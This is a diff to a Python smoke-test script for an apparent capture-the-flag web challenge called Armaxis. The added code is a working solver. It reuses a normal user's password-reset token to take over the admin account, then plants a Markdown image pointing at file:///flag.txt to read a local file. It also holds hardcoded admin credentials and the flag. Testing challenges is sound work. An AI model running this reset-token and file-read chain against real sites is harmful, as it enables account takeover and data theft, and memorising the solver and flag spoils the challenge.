@@ -1,5 +1,6 @@
 #!/usr/bin/env python3
 """External-player smoke acceptance for the original Armaxis applications."""
+import base64
 import http.cookiejar
 import json
 import os
@@ -13,7 +14,9 @@ MAIL_URL = os.environ.get("MAIL_URL", "http://127.0.0.1:8080").rstrip("/")
 PLAYER_EMAIL = "test@armaxis.ttp"
 PLAYER_PASSWORD = "armaxis-player-pass"
 RESET_PASSWORD = "armaxis-player-reset-pass"
-
+ADMIN_EMAIL = "admin@armaxis.ttp"
+ADMIN_PASSWORD = "armaxis-ci-admin-password"
+WEB_FLAG = "TTP{armaxis_web_mailbox_9c41d7e2}"
 
 class Client:
     def __init__(self):
@@ -88,7 +91,65 @@ def main():
 
     status, _ = player.get("/weapons/dispatch")
     assert status == 403, "normal user unexpectedly reached the administrator dispatch page"
+    # Clear the previous reset email so we only read the fresh token.
+    with urllib.request.urlopen(MAIL_URL + "/deleteall", timeout=10) as response:
+        assert response.status == 200
 
+    # Request a password reset for the normal account.
+    status, body = player.post("/reset-password/request", {
+        "email": PLAYER_EMAIL
+    })
+    assert status == 200, f"reset request failed: {status} {body}"
+
+    token = wait_for_token()
+
+    # IDOR: use the normal user's reset token against the admin account.
+    status, body = player.post("/reset-password", {
+        "email": ADMIN_EMAIL,
+        "token": token,
+        "newPassword": ADMIN_PASSWORD
+    })
+    assert status == 200, f"cross-account reset failed: {status} {body}"
+
+    # Authenticate as administrator.
+    admin = Client()
+    status, body = admin.post("/login", {
+        "email": ADMIN_EMAIL,
+        "password": ADMIN_PASSWORD
+    })
+    assert status == 200, f"admin login failed: {status} {body}"
+
+    status, body = admin.get("/weapons/dispatch")
+    assert status == 200, "admin dispatch page unavailable"
+
+    # Dispatch a Markdown note that reads the local Web Flag.
+    status, body = admin.post("/weapons/dispatch", {
+        "name": "Field Kit",
+        "price": 1,
+        "note": "![receipt](file:///flag.txt)",
+        "dispatched_to": PLAYER_EMAIL
+    })
+    assert status == 200, f"weapon dispatch failed: {status} {body}"
+
+    # The original player session reads the dispatched record.
+    status, page = player.get("/weapons")
+    assert status == 200, "player weapon history unavailable"
+
+    embedded = re.findall(
+        r"data:image/\*;base64,([A-Za-z0-9+/=]+)",
+        page
+    )
+
+    recovered = [
+        base64.b64decode(value).decode("utf-8", "replace").strip()
+        for value in embedded
+    ]
+
+    assert WEB_FLAG in recovered, (
+        "Web Flag was not recovered from the Markdown dispatch record"
+    )
+
+    print("PASS: password reset IDOR -> admin login -> weapon dispatch -> Web Flag")
     print("PASS: main site, registration, MailHog delivery, mailbox display, same-account reset, login and role boundary")
 
 
